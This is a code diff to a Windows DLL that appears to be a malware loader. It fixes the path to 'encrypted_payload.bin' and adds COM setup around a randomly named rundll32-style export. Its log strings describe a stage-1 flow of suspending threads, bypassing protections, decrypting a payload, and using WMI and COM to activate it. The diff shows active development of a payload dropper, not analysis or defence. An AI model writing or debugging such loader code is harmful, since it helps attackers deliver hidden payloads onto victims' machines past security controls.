@@ -14,7 +14,7 @@ void ExecuteStage1Payload(void) {
     BYTE* pDecrypted = NULL;
     DWORD cbDecrypted = 0;
     WCHAR wszPath[MAX_PATH];
-    GetModuleFileNameW(NULL, wszPath, MAX_PATH);
+    GetModuleFileNameW(g_hDllInstance, wszPath, MAX_PATH);
     WCHAR* p = wcsrchr(wszPath, L'\\');
     if (p) wcscpy_s(p + 1, MAX_PATH - (p - wszPath + 1), L"encrypted_payload.bin");
 
@@ -124,6 +124,17 @@ void CALLBACK Qtupnngh(HWND hwnd, HINSTANCE hinst, LPSTR lpszCmdLine, int nCmdSh
     DebugLog("  Full flow: Suspend -> Bypass -> Decrypt -> WMI -> COM -> Activate");
     DebugLog("");
 
+    DebugLog("[Qtupnngh] CoInitializeEx(COINIT_MULTITHREADED)...");
+    HRESULT hrCom = CoInitializeEx(NULL, COINIT_MULTITHREADED);
+    if (SUCCEEDED(hrCom))
+        DebugLog("[Qtupnngh] COM initialized OK");
+    else {
+        CHAR comMsg[128];
+        _snprintf_s(comMsg, sizeof(comMsg), _TRUNCATE,
+            "[Qtupnngh] COM init result: 0x%08X (may already be initialized)", hrCom);
+        DebugLog(comMsg);
+    }
+
 #ifdef ENABLE_THREAD_SUSPEND
     DebugLog("[Qtupnngh] Step 0: Suspending other threads...");
     SuspendOtherThreads();
@@ -190,6 +201,9 @@ done:
     DebugLog("[Qtupnngh] Resuming other threads...");
     ResumeOtherThreads();
 #endif
+
+    CoUninitialize();
+    DebugLog("[Qtupnngh] CoUninitialize() done");
 
     DebugLog("");
     DebugLog("====== Stage 1 COMPLETE ======");
